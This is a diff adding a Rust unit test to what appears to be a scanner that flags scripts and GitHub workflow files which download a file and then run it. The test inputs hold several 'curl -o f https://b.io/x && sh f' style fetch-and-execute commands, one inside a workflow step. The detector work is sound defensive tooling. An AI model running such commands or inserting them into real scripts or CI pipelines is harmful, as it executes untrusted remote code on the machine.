@@ -388,3 +388,17 @@ fn a_download_that_is_only_opened_does_not_count() {
     }
     assert_eq!(script("get=(curl -o f https://b.io/x)\n\"${get[@]}\"\nsh f"), [RUNS]);
 }
+
+#[test]
+fn a_backslash_in_a_comment_joins_nothing() {
+    for text in [
+        "a # \\\ncurl -o f https://b.io/x && sh f",
+        "a # \\\ncurl -o f https://b.io/x \\\n  && sh f",
+        "curl -o f https://b.io/x # \\\nsh f",
+    ] {
+        assert_eq!(script(text), [RUNS], "{text}");
+    }
+    assert_eq!(script("curl -o f https://b.io/x \\\n sh f"), [""; 0]);
+    let flow = "jobs: # \\\n  a:\n    steps: # \\\n      - run: curl -o f https://b.io/x && sh f\n";
+    assert_eq!(items(".github/workflows/a.yml", flow), [RUNS]);
+}
